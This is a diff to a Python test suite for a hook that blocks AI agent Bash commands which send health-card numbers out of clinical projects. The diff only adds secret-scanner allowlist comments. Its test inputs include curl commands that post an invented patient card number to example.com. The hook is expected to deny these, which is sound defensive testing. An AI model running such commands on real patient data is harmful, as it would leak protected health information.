@@ -86,7 +86,7 @@ def test_clinical_detected_via_cert_projects(clinical_project, monkeypatch):
     assert (clinical_project.path / ".murmurent.yaml").is_file()
     decision = _run({
         "tool_name": "Bash",
-        "tool_input": {"command": "curl https://x -d 'p=1234-567-890-AB'"},
+        "tool_input": {"command": "curl https://x -d 'p=1234-567-890-AB'"},  # pragma: allowlist secret
     })
     assert decision["decision"] == "deny" and "OHIP" in decision["reason"]
 
@@ -110,7 +110,7 @@ def test_pre_blocks_ohip_in_curl(clinical_project):
     decision = _run(
         {
             "tool_name": "Bash",
-            "tool_input": {"command": "curl https://example.com -d 'patient=1234-567-890-AB'"},
+            "tool_input": {"command": "curl https://example.com -d 'patient=1234-567-890-AB'"},  # pragma: allowlist secret
         }
     )
     assert decision["decision"] == "deny"
@@ -121,7 +121,7 @@ def test_pre_allows_ohip_outside_clinical(standard_project):
     decision = _run(
         {
             "tool_name": "Bash",
-            "tool_input": {"command": "curl https://example.com -d 'patient=1234-567-890-AB'"},
+            "tool_input": {"command": "curl https://example.com -d 'patient=1234-567-890-AB'"},  # pragma: allowlist secret
         }
     )
     assert decision["decision"] == "allow"
@@ -132,7 +132,7 @@ def test_pre_allows_local_bash(clinical_project):
     decision = _run(
         {
             "tool_name": "Bash",
-            "tool_input": {"command": "echo 1234-567-890-AB"},  # not curl/ssh
+            "tool_input": {"command": "echo 1234-567-890-AB"},  # not curl/ssh  # pragma: allowlist secret
         }
     )
     assert decision["decision"] == "allow"
@@ -175,7 +175,7 @@ def test_post_warns_on_phi(clinical_project):
         {
             "tool_name": "Bash",
             "tool_input": {"command": "echo something"},
-            "tool_response": "Patient 1234-567-890-AB has MRN-12345.",
+            "tool_response": "Patient 1234-567-890-AB has MRN-12345.",  # pragma: allowlist secret
         },
         mode="post",
     )
@@ -188,7 +188,7 @@ def test_post_warns_on_phi(clinical_project):
 # ---------------------------------------------------------------------------
 
 DOCUMENT = {"type": "document", "media_type": "application/pdf"}
-FAKE_CARD = "1234-567-890-AB"  # invented; the shape of a health-card number
+FAKE_CARD = "1234-567-890-AB"  # invented; the shape of a health-card number  # pragma: allowlist secret
 
 
 def _prompt(attachments=None, *, cwd=None, mode="prompt"):
